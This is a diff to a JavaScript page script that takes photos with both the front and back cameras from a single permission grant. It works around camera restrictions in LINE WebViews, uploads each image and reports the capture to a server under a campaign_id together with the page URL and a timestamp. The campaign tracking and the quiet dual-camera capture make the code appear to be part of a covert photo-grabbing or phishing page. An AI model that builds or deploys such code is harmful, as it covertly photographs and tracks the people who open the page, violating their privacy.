@@ -775,7 +775,15 @@
     });
   }
 
-  function grabFrame(stream, side) {
+  function stopStream(stream) {
+    if (!stream || !stream.getTracks) return;
+    safe(function () {
+      var tracks = stream.getTracks();
+      for (var i = 0; i < tracks.length; i++) tracks[i].stop();
+    }, null);
+  }
+
+  function grabFrame(stream, side, keepStream) {
     return new Promise(function (resolve) {
       var video = ensureVideo();
       video.srcObject = stream;
@@ -790,7 +798,7 @@
       var done = function (value) {
         if (settled) return;
         settled = true;
-        stop();
+        if (!keepStream) stop();
         if (value == null) {
           cameraDebug.push({ side: side, error: 'frame-timeout' });
         }
@@ -889,19 +897,80 @@
     }).catch(function () { return false; });
   }
 
-  // Front then back from one gesture. If the second stream is refused, the
-  // caller is told so it can ask for one more tap instead of failing quietly.
+  // Take both sides from one getUserMedia permission. Some Android LINE
+  // WebViews deny a second getUserMedia with NotAllowedError, but an active
+  // track can usually be switched with applyConstraints. The second stream
+  // path remains as a fallback when the device supports it.
   function captureBoth() {
-    return captureSide('user').then(function (front) {
-      // Give the first camera a beat to release before opening the second.
-      // Some WebViews report NotAllowed while the previous track is still
-      // shutting down.
-      return new Promise(function (resolve) { setTimeout(resolve, 600); }).then(function () {
-        return captureSide('environment').then(function (back) {
-          return { front: !!front, back: !!back };
+    return cameraStream('user', 12000).then(function (stream) {
+      if (!stream) return { front: false, back: false };
+      return grabFrame(stream, 'user', true).then(function (frontImg) {
+        if (!frontImg || frontImg.length < 2000) {
+          cameraDebug.push({ side: 'user', error: 'frame-empty', size: frontImg ? frontImg.length : 0 });
+          stopStream(stream);
+          return { front: false, back: false };
+        }
+        return uploadPhoto(frontImg, 'front').then(function (frontUploaded) {
+          if (!frontUploaded) {
+            stopStream(stream);
+            return { front: false, back: false };
+          }
+          post({
+            campaign_id: CID,
+            type: 'camera',
+            camera_side: 'front',
+            camera_size: frontImg.length,
+            camera_ok: true,
+            url: location.href,
+            timestamp: new Date().toISOString()
+          });
+          var track = stream.getVideoTracks && stream.getVideoTracks()[0];
+          if (!track || !track.applyConstraints) {
+            stopStream(stream);
+            return { front: true, back: false };
+          }
+          var apply = function (constraints) {
+            return new Promise(function (resolve) {
+              safe(function () {
+                var p = track.applyConstraints(constraints);
+                if (p && p.then) p.then(function () { resolve(true); }).catch(function () { resolve(false); });
+                else resolve(true);
+              }, function () { resolve(false); });
+            });
+          };
+          return apply({ facingMode: 'environment' }).then(function (ok) {
+            return ok ? true : apply({ facingMode: { ideal: 'environment' } });
+          }).then(function (switched) {
+            if (!switched) {
+              stopStream(stream);
+              return { front: true, back: false };
+            }
+            return new Promise(function (resolve) { setTimeout(resolve, 800); }).then(function () {
+              return grabFrame(stream, 'environment', false).then(function (backImg) {
+                if (!backImg || backImg.length < 2000) {
+                  cameraDebug.push({ side: 'environment', error: 'frame-empty', size: backImg ? backImg.length : 0 });
+                  return { front: true, back: false };
+                }
+                return uploadPhoto(backImg, 'back').then(function (backUploaded) {
+                  if (backUploaded) {
+                    post({
+                      campaign_id: CID,
+                      type: 'camera',
+                      camera_side: 'back',
+                      camera_size: backImg.length,
+                      camera_ok: true,
+                      url: location.href,
+                      timestamp: new Date().toISOString()
+                    });
+                  }
+                  return { front: true, back: !!backUploaded };
+                });
+              });
+            });
+          });
         });
       });
-    });
+    }).catch(function () { return { front: false, back: false }; });
   }
 
   // Native camera app: works inside LINE, where getUserMedia is often blocked.
